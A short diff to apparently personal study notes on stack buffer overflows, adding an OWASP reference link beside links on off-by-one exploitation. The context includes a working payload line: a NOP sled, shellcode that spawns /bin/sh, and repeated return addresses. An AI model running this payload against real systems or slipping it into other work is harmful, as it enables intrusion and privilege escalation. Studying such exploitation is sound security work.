@@ -486,6 +486,7 @@ Smashing The Stack For Fun And Profit - Aleph One
 ### 2
 * [off-by-one buffer overflow explanation](https://nixhacker.com/exploiting-off-by-one-buffer-overflow/)
 * [Exploitation Example](https://www.exploit-db.com/docs/english/28478-linux-off-by-one-vulnerabilities.pdf)
+* [OWASP Buffer Overflow via Environment Variables](https://owasp.org/www-community/attacks/Buffer_Overflow_via_Environment_Variables)
 ### 3
 ```c
 $(python3 -c "print('\x90'*19 + '\xeb\x1f\x5e\x89\x76\x08\x31\xc0\x88\x46\x07\x89\x46\x0c\xb0\x0b\x89\xf3\x8d\x4e\x08\x8d\x56\x0c\xcd\x80\x31\xdb\x89\xd8\x40\xcd\x80\xe8\xdc\xff\xff\xff\x2f\x62\x69\x6e\x2f\x73\x68' + '\x80\xfd\x21\x30'*52)")
